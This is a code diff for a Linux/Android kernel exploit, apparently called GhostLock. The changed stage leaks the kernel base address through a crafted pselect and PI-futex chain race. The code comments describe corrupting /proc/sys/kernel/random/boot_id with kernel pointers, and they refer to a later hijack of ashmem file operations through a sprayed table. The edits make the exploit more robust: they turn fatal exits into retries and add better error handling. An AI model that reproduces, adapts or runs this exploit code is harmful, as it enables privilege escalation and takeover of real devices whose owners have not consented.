@@ -44,6 +44,13 @@ static int slide_immediate_bootid_len;
 char slide_true_bootid[80];
 int slide_true_bootid_len;
 
+/* AUDIT A-10 (round 24, 2026-12-12): how many slide attempts got far enough to
+ * land the GhostLock store. Each one leaves the boot_id render slot pointing at
+ * the nfnetlink loggers array, so this count is literally "how many times we
+ * dirtied /proc/sys/kernel/random/boot_id". Non-zero means the process must not
+ * exit without the downstream repair running. */
+int slide_polluted_attempts;
+
 static void slide_stage(const char *name) {
   dprintf(STDERR_FILENO, "SLIDE_STAGE:%s\n", name);
   fsync(STDERR_FILENO);
@@ -71,6 +78,10 @@ int slide_pselect_put_global_word(
   if (global_word < 0) {
     return 0;
   }
+  /* AUDIT 2026-12-05: guard the division below. */
+  if (words_per_set <= 0) {
+    return 0;
+  }
 
   int set_idx = global_word / words_per_set;
   int word_idx = global_word % words_per_set;
@@ -96,10 +107,16 @@ void slide_pselect_put_waiter_word(
   int placed = slide_pselect_put_global_word(
       in, out, ex, words_per_set, global_word, value);
   if (!placed) {
-    pr_warning("slide pselect cannot place %s waiter_word=%d global_word=%d "
-               "words_per_set=%d nfds=%d\n",
-               name, waiter_word, global_word, words_per_set,
-               SLIDE_PSELECT_NFDS);
+    /*
+     * AUDIT L2 (2026-12-05): a dropped waiter word means the kernel reads
+     * garbage for wake_state/ww_ctx and the wake path panics. This is a
+     * compile-time layout error (NFDS too small), not a runtime condition —
+     * fail fast instead of warning and continuing into a panic.
+     */
+    pr_error("slide pselect cannot place %s waiter_word=%d global_word=%d "
+             "words_per_set=%d nfds=%d (NFDS too small for the waiter layout)\n",
+             name, waiter_word, global_word, words_per_set,
+             SLIDE_PSELECT_NFDS);
   }
 }
 
@@ -286,15 +303,28 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
   disable_rseq_for_thread();
   pin_to_core(CONSUMER_CORE);
 
-  /* Wait for waiter to set its tid. */
+  /*
+   * AUDIT D-3 (round 5, 2026-12-12): both waits below used
+   * `__asm__ volatile("yield")`. On arm64 YIELD is a scheduling HINT, not a
+   * deschedule — and this thread is pinned to CONSUMER_CORE, so it spun that
+   * core at 100% from thread creation until the requeue finally landed
+   * (SLIDE_WAIT_SECONDS=30s timeout, up to SLIDE_MAX_ATTEMPTS=20 rounds).
+   * If the waiter never published a tid, the first loop never ended at all.
+   *
+   * The a.so timing that matters is the usleep(50000) AFTER the go signal,
+   * so 200us of poll granularity here cannot perturb the PI-walk timing.
+   * A bounded iteration count is deliberately NOT used: the previous
+   * behaviour was "wait forever", and turning a hang into a silent
+   * mis-timed sched_setattr() would be worse than sleeping.
+   */
   int tid;
   while (!(tid = atomic_load(&slide_waiter_tid))) {
-    __asm__ volatile("yield" ::: "memory");
+    usleep(200);
   }
 
   while (!atomic_load(&slide_consume_begin) ||
          !atomic_load(&slide_consume_go)) {
-    __asm__ volatile("yield" ::: "memory");
+    usleep(200);
   }
 
   /* a.so slide_consumer_thread: after go==1, usleep(50000) then ONE
@@ -374,7 +404,13 @@ void *slide_waiter_thread(void *arg __attribute__((unused))) {
   atomic_store(&slide_route_done, 1);
 
   for (;;) {
-    sleep(1);
+    /*
+     * AUDIT D-3 (round 5, 2026-12-12): was sleep(1). Same class as D-5
+     * below: this thread lives as long as the forked slide child does, and
+     * its only observer (slide_route_done, set above) has already been
+     * signalled. Nothing needs a 1 Hz wakeup here.
+     */
+    sleep(30);
   }
 }
 
@@ -401,7 +437,15 @@ void *slide_owner_thread(void *arg __attribute__((unused))) {
   /* Signal consumer: waiter is ready for PI chain walk. */
   /* Consumer should call sched_setattr(waiter_tid) to walk PI chain. */
   for (;;) {
-    sleep(1);
+    /*
+     * AUDIT D-5 (round 5, 2026-12-12): was sleep(1). This thread is one of
+     * three created per slide attempt (SLIDE_MAX_ATTEMPTS=20, each in a
+     * forked child), and it never exits — it parks here while still HOLDING
+     * slide_f_pi_chain. sleep(1) is a 1 Hz timer wakeup for as long as the
+     * child lives. Raise it to 30s: the only observer was the deadlock flag
+     * set above, and nothing waits on this thread again.
+     */
+    sleep(30);
   }
 }
 
@@ -754,14 +798,48 @@ int slide_leak_kernel_base(void) {
     }
 
     int raw_fds[2];
-    SYSCHK(pipe(raw_fds));
+    if (pipe(raw_fds) != 0) {
+      pr_warning("slide attempt %d: pipe failed errno=%d; skipping attempt\n",
+                 attempt, errno);
+      fsync(STDERR_FILENO);
+      continue;
+    }
     int fds[2];
-    fds[0] = SYSCHK(fcntl(raw_fds[0], F_DUPFD, SLIDE_PSELECT_NFDS + 128));
-    fds[1] = SYSCHK(fcntl(raw_fds[1], F_DUPFD, SLIDE_PSELECT_NFDS + 129));
-    SYSCHK(close(raw_fds[0]));
-    SYSCHK(close(raw_fds[1]));
+    fds[0] = fcntl(raw_fds[0], F_DUPFD, SLIDE_PSELECT_NFDS + 128);
+    fds[1] = fcntl(raw_fds[1], F_DUPFD, SLIDE_PSELECT_NFDS + 129);
+    /*
+     * AUDIT A-10 (round 24, 2026-12-12): these were SYSCHK() = pr_error() =
+     * exit(-1). Everything from here on runs AFTER the GhostLock store may have
+     * landed, so an exit is exactly the situation we must avoid; a failed dup2
+     * target just means this attempt cannot run, which is a miss, not a fatal.
+     */
+    if (fds[0] < 0 || fds[1] < 0) {
+      pr_warning("slide attempt %d: F_DUPFD failed (fds=%d,%d errno=%d); "
+                 "skipping attempt\n", attempt, fds[0], fds[1], errno);
+      fsync(STDERR_FILENO);
+      if (fds[0] >= 0) close(fds[0]);
+      if (fds[1] >= 0) close(fds[1]);
+      close(raw_fds[0]);
+      close(raw_fds[1]);
+      continue;
+    }
+    close(raw_fds[0]);
+    close(raw_fds[1]);
 
-    pid_t child = SYSCHK(fork());
+    pid_t child = fork();
+    if (child < 0) {
+      /*
+       * fork() can genuinely fail with EAGAIN under pid pressure, and this is
+       * the same failure family as the slide requeue EAGAIN seen on hardware.
+       * Report the miss and let the retry ladder decide; never exit.
+       */
+      pr_warning("slide attempt %d: fork failed errno=%d; skipping attempt\n",
+                 attempt, errno);
+      fsync(STDERR_FILENO);
+      close(fds[0]);
+      close(fds[1]);
+      continue;
+    }
     if (child == 0) {
       SYSCHK(close(fds[0]));
       disable_rseq_for_thread();
@@ -780,7 +858,7 @@ int slide_leak_kernel_base(void) {
       _exit(1);
     }
 
-    SYSCHK(close(fds[1]));
+    close(fds[1]);
     /* Parent waits for child: 24 bytes {leaked_ptr, hi, stext}. */
     uint64_t payload[3] = {0, 0, 0};
     ssize_t n = 0;
@@ -798,17 +876,65 @@ int slide_leak_kernel_base(void) {
       /* Child timed out after 60s -> pselect hung (EDEADLK kernel).
        * Kill and retry. */
       pr_warning("slide attempt %d child timeout, killing child\n", attempt);
-      SYSCHK(syscall(SYS_kill, child, 9));
+      /*
+       * AUDIT L (2026-12-05): this used to be SYSCHK(kill(...)). kill()
+       * returns ESRCH when the child exited between the select timeout and
+       * this call, and SYSCHK expands to pr_error() → exit(-1), which aborted
+       * the whole exploit instead of retrying. Treat ESRCH as success.
+       */
+      if (kill(child, SIGKILL) != 0 && errno != ESRCH) {
+        pr_warning("slide kill child=%d failed errno=%d (continuing)\n", child,
+                   errno);
+      }
     }
-    SYSCHK(close(fds[0]));
+    /*
+     * AUDIT A-10 (round 24, 2026-12-12): close/waitpid were SYSCHK() = exit(-1).
+     * Neither can meaningfully fail here (the fd is ours, the child is ours and
+     * already reaped-or-killable), but "cannot meaningfully fail" is exactly the
+     * reasoning that put exit() inside the dirty window in the first place.
+     * Warn and keep going — a missed close is a leak, an exit is an outage.
+     */
+    if (close(fds[0]) != 0) {
+      pr_warning("slide attempt %d: close(fds[0]) failed errno=%d\n", attempt,
+                 errno);
+    }
     int status = 0;
-    SYSCHK(waitpid(child, &status, 0));
+    if (waitpid(child, &status, 0) < 0) {
+      pr_warning("slide attempt %d: waitpid failed errno=%d; treating as "
+                 "failed attempt\n", attempt, errno);
+      fsync(STDERR_FILENO);
+      slide_polluted_attempts++;
+      continue;
+    }
     uint64_t stext = payload[2];
     if (n != (ssize_t)sizeof(payload) || !WIFEXITED(status) ||
         WEXITSTATUS(status) != 0 || !stext) {
       int ex = WIFEXITED(status) ? WEXITSTATUS(status) : -1;
       pr_warning("slide attempt %d failed n=%zd status=%d exit=%d\n",
                  attempt, n, status, ex);
+      /*
+       * AUDIT A-10 (round 24, 2026-12-12): every attempt that reaches pselect
+       * has ALREADY overwritten the boot_id render slot — that is how
+       * GhostLock works, the write is the primitive, not a side effect. So a
+       * failed attempt leaves /proc/sys/kernel/random/boot_id full of kernel
+       * pointer bytes and keeps it that way until something repairs it.
+       *
+       * The repair CANNOT happen here: restore_slide_boot_id() needs
+       * configfs_write_once(), which only works once *ashmem_misc.fops points
+       * at the sprayed table, and that hijack does not happen until
+       * main.c's set_pselect_write_mode() far downstream. In the slide stage
+       * our only primitive is the constrained GhostLock store, which can write
+       * a chosen pointer but not "the true UUID".
+       *
+       * What we CAN control is how many times we repeat the damage, and whether
+       * we stop at all. Measured: a 115s budget only fits ~3 attempts, so the
+       * remaining 17 slots of SLIDE_MAX_ATTEMPTS were never a real retry
+       * opportunity — they were just headroom for a poll that always timed out
+       * first. Track the pollution so the caller can report it truthfully and,
+       * more importantly, so a run where every attempt fails does not keep
+       * silently re-dirtying the buffer.
+       */
+      slide_polluted_attempts++;
       continue;
     }
     /* Restore leak metadata in parent from pipe (strict text-KIMAGE + hybrid). */
